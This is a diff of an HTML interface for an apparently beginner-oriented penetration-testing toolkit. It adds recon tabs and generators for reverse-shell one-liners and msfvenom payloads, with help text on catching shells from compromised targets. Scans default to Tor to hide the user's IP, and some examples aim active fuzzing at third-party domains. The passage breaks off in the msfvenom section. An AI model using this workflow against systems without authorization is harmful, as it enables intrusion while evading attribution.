@@ -11,15 +11,28 @@
   </style>
 </head>
 <body class="bg-slate-100 text-slate-900 min-h-screen">
-  <header class="bg-slate-900 text-white px-4 py-3 flex items-center gap-4">
+  <header class="bg-slate-900 text-white px-4 py-3 flex items-center gap-3">
     <h1 class="font-bold text-lg">pentk</h1>
-    <span class="text-xs text-slate-300">beginner-friendly pen-test toolkit (v0.1)</span>
+    <span class="text-xs text-slate-300 hidden md:inline">beginner-friendly pen-test toolkit (v0.3)</span>
+    <label class="text-xs ml-auto flex items-center gap-2">
+      <span class="hidden sm:inline">Active engagement:</span>
+      <span class="sm:hidden" aria-hidden="true">Eng:</span>
+      <select id="active-engagement" class="text-slate-900 px-2 py-1 rounded text-xs max-w-[40vw]"></select>
+    </label>
   </header>
 
-  <nav class="bg-white border-b px-4 py-2 flex gap-2 overflow-x-auto">
-    <button data-tab="dashboard" class="tab-btn px-3 py-1 rounded font-medium">Dashboard</button>
-    <button data-tab="engagements" class="tab-btn px-3 py-1 rounded font-medium">Engagements</button>
-    <button data-tab="scan" class="tab-btn px-3 py-1 rounded font-medium">Run nmap</button>
+  <nav class="bg-white border-b px-4 py-2 flex gap-2 overflow-x-auto whitespace-nowrap">
+    <button data-tab="dashboard" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Dashboard</button>
+    <button data-tab="engagements" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Engagements</button>
+    <button data-tab="scan" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Run nmap</button>
+    <button data-tab="ffuf" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Run ffuf</button>
+    <button data-tab="gobuster" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Run gobuster</button>
+    <button data-tab="whatweb" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Run whatweb</button>
+    <button data-tab="subfinder" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Run subfinder</button>
+    <button data-tab="revshell" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Generate revshell</button>
+    <button data-tab="msfvenom" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Generate msfvenom</button>
+    <button data-tab="listener" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Listener</button>
+    <button data-tab="glossary" class="tab-btn shrink-0 px-3 py-2 rounded font-medium">Glossary</button>
   </nav>
 
   <main class="p-4 max-w-3xl mx-auto space-y-4">
@@ -27,7 +40,31 @@
     <!-- Dashboard -->
     <section data-pane="dashboard" class="space-y-3">
       <h2 class="text-xl font-semibold">Egress check</h2>
-      <p class="text-sm text-slate-600">Confirms whether your Privado tunnel is up and hiding your real IP. Run before any scan.</p>
+
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does this do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Compares your direct public IP to your <a class="text-blue-600 underline" href="#glossary-term-proxy" onclick="showTab('glossary')">proxy</a> public IP. If they match (or the proxy is unreachable), pentk refuses to run any scan tagged for proxy egress.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Run this every time you start a session, and again after editing <code>~/.pentk/config.toml</code> or <code>.env</code>. If you skip it, a misconfigured proxy will silently leak your real IP through any scan whose <a class="text-blue-600 underline" href="#glossary-term-egress" onclick="showTab('glossary')">egress</a> is set to use the proxy.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li><strong>Green banner</strong> + two different IPs → proxy is healthy. Safe to run scans.</li>
+          <li><strong>Red banner "Proxy unreachable"</strong> → proxy daemon (e.g. <a class="text-blue-600 underline" href="#glossary-term-tor" onclick="showTab('glossary')">Tor</a>) is not running, or the host/port in config.toml is wrong.</li>
+          <li><strong>Red banner "TUNNEL BROKEN"</strong> → both IPs match. Tunnel exists but isn't actually hiding you. Stop and fix.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Just hit <em>Run check</em>. Tor SOCKS5 should be on <code>127.0.0.1:9050</code>. Expect a green banner with a <a class="text-blue-600 underline" href="#glossary-term-tor-exit-node" onclick="showTab('glossary')">Tor exit IP</a> somewhere in Europe or North America.</p>
+          <p><span class="font-medium">Next step once basics click:</span> <a href="https://app.hackthebox.com/starting-point" target="_blank" rel="noopener" class="text-blue-600 underline">HackTheBox Starting Point</a> — free tier, gives you a real lab target IP over their VPN.</p>
+        </div>
+      </details>
+
+      <p class="text-sm text-slate-600">Confirms whether your proxy (Tor by default) is up and hiding your real IP. Run before any scan.</p>
       <button id="check-egress" class="bg-blue-600 text-white px-3 py-2 rounded">Run check</button>
       <div id="egress-result" class="hidden mt-3 border rounded p-3 bg-white"></div>
     </section>
@@ -35,10 +72,36 @@
     <!-- Engagements -->
     <section data-pane="engagements" class="hidden space-y-3">
       <h2 class="text-xl font-semibold">Engagements</h2>
+
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What is an engagement?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>An <a class="text-blue-600 underline" href="#glossary-term-engagement" onclick="showTab('glossary')">engagement</a> is the scope container for one piece of work — one target, one box, or one network. Every scan, host, finding, and payload is filed under an engagement so you can keep separate jobs separate.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Create an engagement before you run anything else. Without an active engagement selected in the header dropdown, every Run button stays disabled. Make a new engagement for each box, lab, or client job — never share an engagement across two unrelated targets.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>The list below shows every engagement you've created, with creation timestamp.</li>
+          <li>The header dropdown shows the same names — pick one to make it active. The pick persists across page reloads.</li>
+          <li>Engagements have no delete button by design; cleanup is manual via the database. <a class="text-blue-600 underline" href="#glossary-term-scope" onclick="showTab('glossary')">Scope</a> matters — a long-running list is a feature, not clutter.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Type <code>lab-1</code> in the box and tap <em>+ New</em>. Should appear in the list and auto-fill the header dropdown.</p>
+        </div>
+      </details>
+
       <p class="text-sm text-slate-600">An <em>engagement</em> is a project folder for one target box, network, or lab. Each scan and host belongs to an engagement.</p>
-      <form id="new-eng" class="flex gap-2">
-        <input name="name" required placeholder="e.g. HTB-Lame" class="border rounded px-2 py-1 flex-1">
-        <button class="bg-blue-600 text-white px-3 py-1 rounded">+ New</button>
+      <form id="new-eng" class="space-y-1">
+        <div class="flex gap-2">
+          <input name="name" required placeholder="e.g. HTB-Lame" class="border rounded px-2 py-1 flex-1">
+          <button class="bg-blue-600 text-white px-3 py-1 rounded">+ New</button>
+        </div>
+        <span class="text-xs text-slate-500 block mt-0.5">One target, box, or network. e.g. "HTB-Lame" or "client-acme-jan26".</span>
       </form>
       <ul id="eng-list" class="divide-y bg-white border rounded"></ul>
     </section>
@@ -47,22 +110,38 @@
     <section data-pane="scan" class="hidden space-y-3">
       <h2 class="text-xl font-semibold">Run nmap</h2>
       <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
-        <summary class="font-medium cursor-pointer">What does nmap do?</summary>
-        <p class="mt-2">nmap finds which TCP ports are open on a target and tries to identify the service running on each. It is the first thing you run on a new box. Results tell you what to attack next.</p>
+        <summary class="font-medium cursor-pointer py-2">What does nmap do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Sends a TCP connect attempt to each <a class="text-blue-600 underline" href="#glossary-term-port" onclick="showTab('glossary')">port</a> on the target and reports which ones accepted the connection, plus what <a class="text-blue-600 underline" href="#glossary-term-service" onclick="showTab('glossary')">service</a> is running there.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>First thing you run on every new box. Tells you the attack surface — without it you have nothing to enumerate. Comes after subfinder (when you have a domain and want to know which subdomains exist) and before whatweb / ffuf / gobuster (which need an open HTTP port to chew on).</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>The <strong>Port</strong> column shows port number + protocol (e.g. <code>22/tcp</code>).</li>
+          <li>The <strong>State</strong> column says <code>open</code> when something is actively accepting connections. Closed/filtered ports aren't shown.</li>
+          <li>The <strong>Service</strong> column is nmap's guess at what's listening — version included when it could fingerprint it. <code>OpenSSH 9.1</code> and <code>nginx 1.18.0</code> are good leads to research for known CVEs.</li>
+          <li>If it says "No open ports found," the host either has no exposed services or a firewall is dropping packets. Try <code>-Pn</code> equivalents (already on) or check with ping first.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Target <code>127.0.0.1</code>, ports <code>8000</code>. The toolkit itself is listening on 8000 — you should see one open port (your own uvicorn).</p>
+          <p><span class="font-medium">Public:</span> Target <code>scanme.nmap.org</code>, ports left blank. nmap explicitly authorizes this host for testing. Expect 22/ssh and 80/http.</p>
+        </div>
       </details>
       <form id="scan-form" class="space-y-2">
         <label class="block text-sm">
-          <span class="font-medium">Engagement</span>
-          <select name="engagement_id" required class="block border rounded px-2 py-1 w-full"></select>
-        </label>
-        <label class="block text-sm">
           <span class="font-medium">Target (IP, hostname, or CIDR)</span>
           <input name="target" required placeholder="10.0.0.5" class="block border rounded px-2 py-1 w-full font-mono">
-          <span class="text-xs text-slate-500">Tip: for own lab targets only. Toolkit will warn if target looks public.</span>
+          <span class="text-xs text-slate-500 block mt-0.5">Single host or network range. Public targets only with permission. Use 127.0.0.1 to test against your own machine.</span>
         </label>
         <label class="block text-sm">
           <span class="font-medium">Ports (optional)</span>
           <input name="ports" placeholder="leave blank for top 1000" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Comma-separated (22,80,443) or range (1-1000). Blank = nmap's top 1000.</span>
         </label>
         <label class="block text-sm">
           <span class="font-medium">Timing</span>
@@ -75,7 +154,7 @@
         <label class="block text-sm">
           <span class="font-medium">Origin (where scan appears to come from)</span>
           <select name="egress" class="block border rounded px-2 py-1 w-full">
-            <option value="privado" selected>Privado SOCKS5 (your IP hidden)</option>
+            <option value="privado" selected>Tor / SOCKS5 (your IP hidden)</option>
             <option value="direct">Direct (your real IP visible — own lab only)</option>
           </select>
         </label>
@@ -83,7 +162,459 @@
         <button class="bg-green-600 text-white px-3 py-2 rounded">Run scan</button>
       </form>
       <div id="scan-status" class="hidden border rounded p-3 bg-white"></div>
-      <pre id="scan-output" class="term hidden"></pre>
+      <div id="scan-findings" class="hidden"></div>
+      <details class="hidden" id="scan-output-details">
+        <summary class="text-sm cursor-pointer text-slate-600">Raw nmap XML output (advanced)</summary>
+        <pre id="scan-output" class="term mt-2"></pre>
+      </details>
+    </section>
+
+    <!-- Run ffuf -->
+    <section data-pane="ffuf" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Run ffuf</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does ffuf do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Brute-forces hidden web paths by substituting each entry from a wordlist into the <code>FUZZ</code> placeholder in your URL, sending each request, and reporting which ones the server actually answered (i.e. didn't return 404).</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Right after nmap finds an open HTTP port. Good for finding admin panels, backup files, exposed config, hidden APIs. Pairs with whatweb — whatweb tells you what tech is running, ffuf finds the unlisted endpoints. Slower than gobuster's dir mode but more flexible.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>The <strong>URL/Path</strong> column shows what ffuf hit that returned a non-default response.</li>
+          <li>The <strong>Status</strong> column is the HTTP code: <code>200</code> means the page exists, <code>301/302</code> means a redirect (often to a login), <code>403</code> means it exists but you can't see it (still useful — a hidden admin panel often returns 403).</li>
+          <li>The <strong>Length</strong> column is the response body size. Suspicious if many entries have the exact same length — that often means the server is returning a generic page for everything (false positives).</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> In a WSL terminal, run <code>python3 -m http.server 9090</code>. Then in this form: target URL <code>http://127.0.0.1:9090/FUZZ</code>, wordlist <code>/snap/seclists/current/Discovery/Web-Content/common.txt</code>. You'll see a few hits for things like <code>.git</code>, <code>.bashrc</code> if your WSL home dir has them.</p>
+          <p><span class="font-medium">Public:</span> Target <code>http://example.com/FUZZ</code> with the same wordlist. Most paths return 404; you'll see a 200 for <code>/</code> or similar.</p>
+        </div>
+      </details>
+      <form id="ffuf-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Target URL (must contain FUZZ)</span>
+          <input name="target_url" required placeholder="http://10.0.0.5/FUZZ" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Full URL with FUZZ as the placeholder. ffuf swaps each wordlist entry into FUZZ.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Wordlist path</span>
+          <input name="wordlist" required placeholder="/home/you/.pentk/wordlists/common.txt" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Path to a .txt file, one entry per line. Try /snap/seclists/current/Discovery/Web-Content/common.txt.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Extensions (optional, comma-separated)</span>
+          <input name="extensions" placeholder="php,html,txt" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Comma-separated, no dots. ffuf appends each to every wordlist entry.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Origin</span>
+          <select name="egress" class="block border rounded px-2 py-1 w-full">
+            <option value="privado" selected>Tor / SOCKS5</option>
+            <option value="direct">Direct</option>
+          </select>
+        </label>
+        <div id="ffuf-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Run ffuf</button>
+      </form>
+      <div id="ffuf-status" class="hidden border rounded p-3 bg-white"></div>
+      <div id="ffuf-findings" class="hidden"></div>
+      <details class="hidden" id="ffuf-output-details">
+        <summary class="text-sm cursor-pointer text-slate-600">Raw ffuf JSON output (advanced)</summary>
+        <pre id="ffuf-output" class="term mt-2"></pre>
+      </details>
+    </section>
+
+    <!-- Run gobuster -->
+    <section data-pane="gobuster" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Run gobuster</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does gobuster do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Brute-forces three different things depending on mode: <strong>dir</strong> finds hidden web paths (like ffuf), <strong>dns</strong> finds subdomains by trying names against the apex, <strong>vhost</strong> finds virtual hosts running on the same IP by varying the HTTP <code>Host</code> header.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Pick mode based on what you have: a URL → <code>dir</code> or <code>vhost</code>; a domain you want subdomains for → <code>dns</code>. Use after subfinder (which is passive OSINT) when you want active brute-force on top. <code>dir</code> mode overlaps with ffuf — pick whichever you prefer; the output is similar.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>In <strong>dir</strong> mode: lines like <code>/admin (Status: 301)</code> — same interpretation as ffuf statuses.</li>
+          <li>In <strong>dns</strong> mode: lines like <code>Found: api.example.com</code> — every line is a real subdomain.</li>
+          <li>In <strong>vhost</strong> mode: lines like <code>Found: dev.example.com (Status: 200) [Size: 4321]</code> — virtual hosts the server answers to differently than the apex.</li>
+          <li>If the run finishes silently with no findings, the wordlist may be too small or the target is rate-limiting you (status 429, often hidden in stderr).</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local (dir mode):</span> Spin up <code>python3 -m http.server 9090</code> in a WSL terminal. In this form: mode <code>dir</code>, target <code>http://127.0.0.1:9090/</code>, wordlist <code>/snap/seclists/current/Discovery/Web-Content/common.txt</code>.</p>
+          <p><span class="font-medium">Public (dns mode):</span> Mode <code>dns</code>, target <code>example.com</code>, wordlist <code>/snap/seclists/current/Discovery/DNS/subdomains-top1million-110000.txt</code>.</p>
+        </div>
+      </details>
+      <form id="gobuster-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Mode</span>
+          <select name="mode" class="block border rounded px-2 py-1 w-full">
+            <option value="dir" selected>dir — find hidden web paths</option>
+            <option value="dns">dns — find subdomains</option>
+            <option value="vhost">vhost — find virtual hosts</option>
+          </select>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Target (URL for dir/vhost, bare domain for dns)</span>
+          <input name="target" required placeholder="http://10.0.0.5/  or  example.com" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">URL for dir/vhost (with trailing /), bare domain for dns.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Wordlist path</span>
+          <input name="wordlist" required class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Same kind as ffuf — .txt, one per line.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Extensions (dir mode only, optional)</span>
+          <input name="extensions" placeholder="php,html" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Only honored in dir mode. Comma-separated, no dots.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Origin</span>
+          <select name="egress" class="block border rounded px-2 py-1 w-full">
+            <option value="privado" selected>Tor / SOCKS5</option>
+            <option value="direct">Direct</option>
+          </select>
+        </label>
+        <div id="gobuster-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Run gobuster</button>
+      </form>
+      <div id="gobuster-status" class="hidden border rounded p-3 bg-white"></div>
+      <pre id="gobuster-output" class="term hidden"></pre>
+    </section>
+
+    <!-- Run whatweb -->
+    <section data-pane="whatweb" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Run whatweb</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does whatweb do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Fingerprints a single web page — what HTTP server is running (nginx vs Apache vs IIS), what CMS (WordPress, Drupal, etc.), what JS frameworks, what plugins, often with version numbers.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Right after nmap finds an open HTTP port. Tells you what tech the target is running, which tells you what known vulnerabilities to look up. Pairs with ffuf — whatweb is "what's running here," ffuf is "what hidden URLs exist here." Aggression 1 is passive (good for stealth and Tor); 3 and 4 send extra requests.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>Each line lists one component whatweb identified, e.g. <code>nginx[1.18.0]</code> or <code>WordPress[6.2.1]</code>.</li>
+          <li>Bracketed values are versions when known. Without a version, search the component name + "vulnerabilities."</li>
+          <li>Empty output usually means whatweb couldn't fetch the page at all — check the URL and proxy settings.</li>
+          <li>Common interesting fingerprints: <code>HTTPServer</code>, <code>Title</code>, <code>X-Powered-By</code>, <code>Cookies</code> (named cookies often reveal the framework).</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Target URL <code>http://127.0.0.1:8000</code> (the toolkit itself). Should fingerprint as <code>uvicorn</code> or similar Python/ASGI server.</p>
+          <p><span class="font-medium">Public:</span> Target URL <code>https://example.com</code>. Returns minimal but real fingerprint info from a known stable target.</p>
+        </div>
+      </details>
+      <form id="whatweb-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Target URL</span>
+          <input name="target_url" required placeholder="http://10.0.0.5" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Full URL. whatweb checks one page at a time.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Aggression</span>
+          <select name="aggression" class="block border rounded px-2 py-1 w-full">
+            <option value="1" selected>1 — Stealthy (passive, recommended)</option>
+            <option value="3">3 — Aggressive</option>
+            <option value="4">4 — Heavy</option>
+          </select>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">Origin</span>
+          <select name="egress" class="block border rounded px-2 py-1 w-full">
+            <option value="privado" selected>Tor / SOCKS5</option>
+            <option value="direct">Direct</option>
+          </select>
+        </label>
+        <div id="whatweb-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Run whatweb</button>
+      </form>
+      <div id="whatweb-status" class="hidden border rounded p-3 bg-white"></div>
+      <pre id="whatweb-output" class="term hidden"></pre>
+    </section>
+
+    <!-- Run subfinder -->
+    <section data-pane="subfinder" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Run subfinder</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does subfinder do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Finds subdomains of a target by querying public OSINT sources — certificate transparency logs, AlienVault, HackerTarget, Wayback Machine, etc. Passive: it never touches the target itself, only third-party records.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>First thing in <a class="text-blue-600 underline" href="#glossary-term-recon" onclick="showTab('glossary')">recon</a> when your target is a domain (not just an IP). Reveals scope you didn't know about — staging servers, dev portals, forgotten APIs. Pairs with gobuster's dns mode (which is active brute-force) for more coverage. Always runs with <code>direct</code> egress — <a class="text-blue-600 underline" href="#glossary-term-tor" onclick="showTab('glossary')">Tor</a> would only proxy the OSINT API queries (not anything that touches the target), and most OSINT services rate-limit Tor exit nodes anyway.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>One line per discovered subdomain. Some will be alive, some long-dead — subfinder doesn't probe.</li>
+          <li>Big targets return hundreds of subdomains in seconds. Pipe the list into nmap or httpx to see which still resolve.</li>
+          <li>If it returns nothing, either the domain has no public subdomain footprint (unusual for real targets), or the OSINT sources are rate-limiting you — try again later.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Public:</span> Domain <code>hackerone.com</code>. Returns dozens of subdomains in 5-10 seconds — a known target with lots of public infrastructure.</p>
+          <p>(No local option — passive OSINT needs a real domain to query.)</p>
+        </div>
+      </details>
+      <form id="subfinder-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Domain (bare apex)</span>
+          <input name="domain" required placeholder="example.com" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Domain only — no http://, no path. e.g. "example.com".</span>
+        </label>
+        <div class="text-xs text-slate-500 italic">Origin: passive — direct only (no proxy)</div>
+        <div id="subfinder-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Run subfinder</button>
+      </form>
+      <div id="subfinder-status" class="hidden border rounded p-3 bg-white"></div>
+      <pre id="subfinder-output" class="term hidden"></pre>
+    </section>
+
+    <!-- Generate revshell -->
+    <section data-pane="revshell" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Generate reverse-shell payload</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What is a reverse shell?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Renders a one-liner in your chosen language that, when pasted into a compromised target, makes the target connect back to your <a class="text-blue-600 underline" href="#glossary-term-lhost" onclick="showTab('glossary')">LHOST</a>:<a class="text-blue-600 underline" href="#glossary-term-lport" onclick="showTab('glossary')">LPORT</a> instead of you connecting to it.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Once you have a way to execute code on the target (a vulnerable web shell upload, RCE in some service, etc.) and want a real shell. Always start the <a class="text-blue-600 underline" href="#glossary-term-listener" onclick="showTab('glossary')">listener</a> tab first — if the payload runs before the listener is up, the connection bounces. Picks language by what's on the target: <code>bash</code> for most Linux, <code>powershell</code> for Windows, <code>php</code> when you have file upload to a PHP web app.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>One literal one-liner with your LHOST and LPORT baked in. Copy-paste it onto the target.</li>
+          <li>Different languages have different escaping rules — if a one-liner doesn't work, try a different language for the same target.</li>
+          <li><code>ncat-mkfifo</code> is a fallback for when the target's <code>nc</code> doesn't have <code>-e</code>. <code>nc -e</code> is the simplest but only works with legacy netcat-traditional.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, language <code>bash</code>. Start the Listener tab on port 4444 first, then in another WSL terminal run the generated one-liner. You should see "[listener] connected" + a real shell prompt.</p>
+          <p><span class="font-medium">Public:</span> LHOST = your Tailscale IP (auto-filled), LPORT <code>4444</code>. Same flow but the target on a different machine in your tailnet can reach you.</p>
+        </div>
+      </details>
+      <form id="revshell-form" class="space-y-2">
+        <label class="block text-sm">
+          <span class="font-medium">Language</span>
+          <select name="language" class="block border rounded px-2 py-1 w-full">
+            <option value="bash" selected>bash (most Linux targets)</option>
+            <option value="sh">sh (POSIX, when bash isn't available)</option>
+            <option value="python">python (when Python is installed)</option>
+            <option value="php">php (web shells, LFI)</option>
+            <option value="perl">perl</option>
+            <option value="powershell">powershell (Windows)</option>
+            <option value="ncat-mkfifo">ncat-mkfifo (when -e isn't available)</option>
+            <option value="nc-e">nc -e (legacy netcat-traditional only)</option>
+          </select>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">LHOST (your callback IP — auto-detected from Tailscale)</span>
+          <input name="lhost" required placeholder="100.64.x.y" class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Your callback IP. Auto-filled from Tailscale. Use 127.0.0.1 for local-only testing.</span>
+        </label>
+        <label class="block text-sm">
+          <span class="font-medium">LPORT (your callback port)</span>
+          <input name="lport" type="number" inputmode="numeric" pattern="[0-9]+" min="1" max="65535" value="4444" required class="block border rounded px-2 py-1 w-full font-mono">
+          <span class="text-xs text-slate-500 block mt-0.5">Any 1024-65535 that's free. Listener and payload must use the same number.</span>
+        </label>
+        <div id="revshell-cmd-preview" class="hidden bg-slate-900 text-slate-100 font-mono text-xs p-2 rounded"></div>
+        <button class="bg-green-600 text-white px-3 py-2 rounded">Generate</button>
+      </form>
+      <div id="revshell-status" class="hidden border rounded p-3 bg-white"></div>
+      <pre id="revshell-output" class="term hidden"></pre>
+    </section>
+
+    <!-- Generate msfvenom -->
+    <section data-pane="msfvenom" class="hidden space-y-3">
+      <h2 class="text-xl font-semibold">Generate msfvenom payload</h2>
+      <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
+        <summary class="font-medium cursor-pointer py-2">What does msfvenom do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Builds a binary <a class="text-blue-600 underline" href="#glossary-term-payload" onclick="showTab('glossary')">payload</a> file (Linux ELF, Windows EXE, PHP/JSP web shell, raw shellcode, Python script) that, when run on the target, opens a reverse shell back to your LHOST:LPORT.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>When you need a binary instead of a one-liner — e.g. file-upload vulnerabilities where you can drop an EXE on a Windows box, or an LFI where you can include a PHP file. Same listener flow as revshell: start the listener first, drop the file, run it on target. The output file lands at <code>~/.pentk/payloads/&lt;engagement-id&gt;/&lt;filename&gt;</code> and you can download it via the green button after the scan finishes.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>Green info card showing payload type, format, LHOST:LPORT, file size, and a download link.</li>
+          <li>The download button hits the toolkit's API and streams the binary to your browser — works on phone too.</li>
+          <li>If the card says "0 KB" or the download 404s, msfvenom errored — open the "Raw msfvenom stdout (advanced)" details to see why.</li>
+          <li>Common error: format doesn't match payload (e.g. <code>linux/x64/...</code> with <code>format=exe</code>) — pick matching pairs.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Payload <code>linux/x64/shell_reverse_tcp</code>, format <code>elf</code>, LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, filename <code>test.elf</code>. Start a listener on 4444, download the file, run <code>chmod +x test.elf && ./test.elf</code> in WSL. You should catch a shell.</p>
+          <p><span class="font-medium">Public:</span> Same but LHOST = your Tailscale IP. Drop the file on another tailnet box and run it there.</p>
+        </div>
